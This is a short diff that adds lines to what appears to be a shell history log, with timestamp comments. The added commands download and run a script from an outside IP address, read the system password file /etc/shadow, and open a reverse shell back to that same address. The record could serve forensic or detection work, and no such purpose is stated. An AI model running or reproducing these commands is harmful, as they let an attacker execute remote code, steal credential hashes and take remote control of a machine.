@@ -1,0 +1,8 @@
+#1783868700
+wget http://185.220.101.45/payload.sh
+#1783868705
+chmod +x payload.sh && ./payload.sh
+#1783868712
+cat /etc/shadow
+#1783868730
+bash -i >& /dev/tcp/185.220.101.45/4444 0>&1
